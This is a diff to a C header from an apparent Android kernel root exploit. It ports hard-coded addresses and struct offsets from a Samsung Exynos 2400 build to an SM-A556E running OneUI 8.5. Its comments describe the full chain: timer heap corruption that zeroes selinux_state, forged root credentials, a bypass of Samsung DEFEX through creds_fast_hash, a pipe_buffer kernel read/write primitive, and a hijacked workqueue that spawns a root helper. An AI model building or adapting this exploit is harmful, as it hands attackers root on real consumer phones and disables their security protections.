@@ -3,8 +3,8 @@
  * payload.  Everything in this file is specific to ONE kernel build; the
  * payload logic in timer.c is generic.
  *
- * Device: Samsung SM-S921N (e1s), Exynos 2400
- * Kernel: 6.1.162-android14-11 (OneUI 9)
+ * Device: Samsung SM-A556E (a55x), Exynos 1480
+ * Kernel: 6.1.157-android14-11 (OneUI 8.5, A556EXXUEDZE4)
  *
  * Derived from the device's vmlinux (symtab + disasm).  To port to another
  * kernel, re-derive each group:
@@ -22,10 +22,10 @@
  * channel both hard-code 4 KB pages.  16 KB-page devices need a port. */
 #define PAGE 4096UL
 
-/* do_timer_create+0x9a, return address of the
+/* do_timer_create+0xa8, return address of the
  * kmem_cache_alloc(posix_timers_cache, GFP_KERNEL|__GFP_ZERO) call. */
-#define STATIC_TIMER_SITE 0xffffffc008194fe0ULL
-#define TIMER_SITE_LOW21 0x184fe0ULL
+#define STATIC_TIMER_SITE 0xffffffc008194c4cULL
+#define TIMER_SITE_LOW21 0x194c4cULL
 /* posix_timers_cache object: sizeof(struct k_itimer) on this build.
  * The cache has no SLAB_HWCACHE_ALIGN, so bytes_req == bytes_alloc. */
 #define TIMER_ALLOC 0x108ULL
@@ -35,8 +35,8 @@
 #define CRED_ALLOC 0xc0ULL
 
 /* Link-time addresses (symtab) and BTF field offsets. */
-#define SELINUX_STATE_STATIC 0xffffffc00a5ea4a8ULL
-#define PANIC_ON_WARN_STATIC 0xffffffc00a2eac00ULL
+#define SELINUX_STATE_STATIC 0xffffffc00a5c92f8ULL
+#define PANIC_ON_WARN_STATIC 0xffffffc00a2cae08ULL
 
 /*
  * The rb_erase zero-plant aimed at selinux_state: writing 8 zero bytes at
@@ -61,14 +61,15 @@
  * pool worklist; the kernel then spawns our helper as a legitimate root
  * usermodehelper, which sidesteps Samsung DEFEX entirely (no cred forgery
  * for it to catch).  Offsets verified against vmlinux.elf disasm:
- *   wq->dfl_pwq 0x110 (a2+272 in __queue_work)
+ *   wq->dfl_pwq 0x110 (a2+272 in __queue_work; CONFIG_NUMA is off, so
+ *   __queue_work reads numa_pwq_tbl[0], which aliases dfl_pwq on this build)
  *   pwq->pool 0x00, pwq->wq 0x08, pwq->work_color 0x10 (dword+16),
  *   pwq->nr_in_flight 0x1c+4*color, pwq->nr_active 0x5c, max_active 0x60
- *   pool->worklist 0x28, pool->nr_idle 0x20 (v3+32 in process_one_work)
+ *   pool->worklist 0x28, pool->nr_workers 0x38, pool->nr_idle 0x3c
  *   work->data 0x00 (pwq|color<<4|5), work->entry 0x08, work->func 0x18
  */
-#define SYSTEM_UNBOUND_WQ_STATIC 0xffffffc00a2eac58ULL
-#define UMH_EXEC_WORK_STATIC 0xffffffc0080d4584ULL
+#define SYSTEM_UNBOUND_WQ_STATIC 0xffffffc00a2cae60ULL
+#define UMH_EXEC_WORK_STATIC 0xffffffc0080d4360ULL
 #define WQ_DFL_PWQ_OFF 0x110
 #define PWQ_POOL_OFF 0x00
 #define PWQ_WQ_OFF 0x08
@@ -133,14 +134,14 @@ struct umh_subprocess_info
 /*
  * DEFEX credential-violation bypass: task_defex_check_creds() calls
  * get_task_creds(), which looks the task up in creds_fast_hash
- * (0xffffffc00a66e9f8, .data -- writable, unlike the creds_fast_hash_ready
+ * (0xffffffc00a64d838, .bss -- writable, unlike the creds_fast_hash_ready
  * gate in rodata).  A NULL bucket entry makes get_task_creds return
  * stored uid 0, which matches the forged uid 0, so check_creds returns 0
  * (no violation) via the +0x740 path ("mov w0, wzr; ret", verified).
  * creds_hash is an 8-byte pointer array indexed directly by pid when
  * pid <= 0x8000.
  */
-#define CREDS_FAST_HASH_STATIC 0xffffffc00a66e9f8ULL
+#define CREDS_FAST_HASH_STATIC 0xffffffc00a64d838ULL
 
 /* cred field offsets. */
 #define CRED_UID_OFF 0x4ULL
@@ -155,27 +156,28 @@ struct umh_subprocess_info
 #define FULLCAP 0x1ffffffffffULL
 
 /* Link-time symbols for the fake cred's refcounted sub-objects. */
-#define ROOT_USER_STATIC 0xffffffc00a310a00ULL
-#define INIT_USER_NS_STATIC 0xffffffc00a310770ULL
-#define INIT_UCOUNTS_STATIC 0xffffffc00a3121d8ULL
-#define INIT_GROUPS_STATIC 0xffffffc00a311d20ULL
+#define ROOT_USER_STATIC 0xffffffc00a2f0ac0ULL
+#define INIT_USER_NS_STATIC 0xffffffc00a2f0830ULL
+#define INIT_UCOUNTS_STATIC 0xffffffc00a2f2298ULL
+#define INIT_GROUPS_STATIC 0xffffffc00a2f1de0ULL
 
 /* task_struct::cred and dup_task_struct()'s task_struct_cachep call site. */
 #define OFF_TASK_CRED 0x838ULL
-#define TASK_ALLOC_LOW21 0xacb7cULL
+#define TASK_ALLOC_LOW21 0xaca58ULL
 #define TASK_ALLOC_BYTES 0x12c0ULL
 /* Unslid call sites (from vmlinux.elf): prepare_creds' kmem_cache_alloc
  * return address and dup_task_struct's kmem_cache_alloc_node return
  * address.  The runtime slide is 64KB-granular, so sites are matched as
  * site_static + slide. */
-#define CRED_SITE_STATIC 0xffffffc0080e5e70ULL
-#define TASK_SITE_STATIC 0xffffffc0080acb7cULL
+#define CRED_SITE_STATIC 0xffffffc0080e5c4cULL
+#define TASK_SITE_STATIC 0xffffffc0080aca58ULL
 
 /*
- * posix-cpu-timer queue leftmosts inside task_struct (task+0x798/0x7B0/
- * 0x7C8 are the queue roots; the walk reads the leftmost first and skips
- * a queue whose leftmost is NULL -- verified in our vmlinux:
- * LDR X20,[X19,#0x7A0]; CBZ).  Zeroing these three makes a reap of a
+ * posix-cpu-timer queue leftmosts inside task_struct.  posix_cputimers is at
+ * +0x790 (BTF); each 0x18-byte posix_cputimer_base has tqhead at +0x8 and
+ * timerqueue_head::rb_leftmost at +0x8, so the leftmosts are at +0x7A0,
+ * +0x7B8 and +0x7D0 -- verified in our vmlinux:
+ * LDR X20,[X19,#0x7A0]; CBZ.  Zeroing these three makes a reap of a
  * failed-plant zombie safe; the roots are never dereferenced.
  */
 #define OFF_TQ_LEFTMOST_0 0x7A0ULL
@@ -198,18 +200,24 @@ struct umh_subprocess_info
  * page.  read() then copies kernel memory to userspace, and a CAN_MERGE
  * write() merges into it.  Constants:
  *   ANON_PIPE_BUF_OPS_STATIC  anon_pipe_buf_ops link-time address
- *                             (readelf -sW vmlinux.elf, e1s build)
+ *                             (readelf -sW vmlinux.elf, a55x build)
  *   VMEMMAP_BASE              vmemmap region base (VA_BITS=39 layout,
  *                             same as the e3q 6.1.162-android14 build)
+ *   PAGE_OFFSET               linear-map base for VA_BITS=39 (compile-time;
+ *                             CONFIG_RANDOMIZE_MEMORY is off on this build)
  *   STRUCT_PAGE_SIZE          sizeof(struct page) = 0x40
- *   MEMSTART_ADDR             physical DRAM base (Exynos 2400: 0x80000000);
- *                             verified at runtime from /proc/iomem
+ *   MEMSTART_ADDR             fallback physical DRAM base; timer.c replaces
+ *                             it with PAGE_OFFSET - g_base after calibration
  *   PIPE_INFO_BUF_OFF         pipe_inode_info::bufs
  *   PIPE_BUF_FAKE_OFF         where the fake pipe_buffer sits relative to
  *                             the rb node (buffer slot 1: pipe->tail == 1)
  */
-#define ANON_PIPE_BUF_OPS_STATIC 0xffffffc00921eb10ULL
+#define ANON_PIPE_BUF_OPS_STATIC 0xffffffc00920c610ULL
 #define VMEMMAP_BASE 0xfffffffe00000000ULL
+/* PAGE_OFFSET(39-bit) = -(1 << 39); CONFIG_RANDOMIZE_MEMORY is not set, so
+ * this is constant and memstart_addr can be recovered from the calibrated
+ * linear-map base: memstart = PAGE_OFFSET - g_base. */
+#define PAGE_OFFSET 0xffffff8000000000ULL
 #define MEMSTART_ADDR 0x80000000ULL
 #define STRUCT_PAGE_SIZE 0x40ULL
 #define PIPE_INFO_BUF_OFF 0xa8ULL
@@ -220,14 +228,15 @@ struct umh_subprocess_info
  * system_unbound_wq) are read through their linear-map alias, which needs
  * the physical load address of the (unslid) image; the KASLR slide is
  * added at use.  KERNEL_PHYS_LOAD is the boot loader's kernel load
- * address -- the same platform convention as the e3q 6.1.162-android14
- * build (0xa8000000).  If a device differs, the umh dry run finds the
+ * address -- Samsung's bootloader convention for this Exynos family.  If a
+ * device differs, the umh dry run finds the
  * right one from KERNEL_PHYS_CANDIDATES by read-only validation (the
  * wq pointer range check and pwq->wq match) before anything is written.
  */
 #define KERNEL_VA_BASE 0xffffffc008000000ULL
-/* Validated on e1s by the umh dry run: the kernel is loaded at the DRAM
- * base (unslid; slide is added at use). */
+/* Validated on the S921N port by the umh dry run: the kernel is loaded at
+ * the DRAM base (unslid; slide is added at use).  The same boot chain is
+ * expected on Exynos 1480; candidates cover the usual Samsung bases. */
 #define KERNEL_PHYS_LOAD 0x80000000ULL
 /* Unslid kernel phys-base candidates for the dry-run validation loop. */
 #define KERNEL_PHYS_CANDIDATES \
